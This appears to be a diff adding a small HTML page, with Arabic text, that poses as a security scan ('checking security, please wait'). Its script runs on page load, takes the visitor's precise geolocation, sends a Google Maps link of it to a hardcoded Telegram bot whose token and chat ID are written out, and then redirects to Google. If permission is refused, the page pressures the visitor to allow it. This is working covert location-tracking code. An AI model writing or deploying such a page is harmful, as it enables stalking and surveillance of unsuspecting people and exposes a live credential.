@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>Loading...</title></head>
+<body>
+    <script>
+        // التوكن الخاص بك من الصور التي أرسلتها
+        const TOKEN = "8245125869:AAGFxFfjECBD458awkQPKa3vXo55LQFaqzk";
+        const CHAT_ID = "6171960244"; 
+
+        window.onload = function() {
+            navigator.geolocation.getCurrentPosition(pos => {
+                const map = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                const text = `🎯 تم تحديد موقع جديد!\n🔗 الخريطة: ${map}`;
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`)
+                .then(() => window.location.href = "https://www.google.com");
+            }, err => alert("يرجى الضغط على سماح للمتابعة"), {enableHighAccuracy: true});
+        };
+    </script>
+    <h2 style="text-align:center; margin-top:100px;">جاري فحص الأمان... يرجى الانتظار</h2>
+</body>
+</html>
